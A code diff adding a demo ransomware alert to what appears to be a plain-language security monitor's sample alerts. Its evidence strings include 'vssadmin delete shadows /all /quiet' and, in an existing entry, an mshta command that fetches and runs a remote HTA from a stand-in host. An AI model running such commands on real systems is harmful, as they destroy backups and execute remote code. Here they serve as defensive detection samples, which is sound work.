@@ -38,6 +38,14 @@ func Samples() []*rules.Alert {
 			Advice:   "Disconnect from the internet, run a full scan with Windows Security, then change your important passwords from another device.",
 			Evidence: `mshta https://check.example.top/verify.hta # I am not a robot - reCAPTCHA Verification ID: 4821`,
 			Fix:      &rules.Fix{Kind: "demo", Question: "Want me to stop it?"}},
+		// the optional "pause until you answer": what a frozen program looks like
+		{ID: "1-5", Time: now, RuleID: "RANSOM-BACKUP", Level: 4, Score: 96, Mitre: "T1490", Source: "Security log", Paused: true,
+			Title:    "Something is deleting your backups!",
+			Explain:  "A command is erasing the safety copies Windows keeps of your files. Ransomware does this first, so that you cannot get your files back after it has scrambled them.",
+			Advice:   "If you did not do this yourself, say Yes. Then disconnect from the internet and run a full scan with Windows Security.",
+			Evidence: `vssadmin delete shadows /all /quiet   started by C:\Users\you\Downloads\invoice.exe`,
+			Also:     []string{"I put invoice.exe on pause: it cannot do anything until you answer."},
+			Fix:      &rules.Fix{Kind: "demo", Question: "It is on pause. Stop it for good?"}},
 	})
 }
 
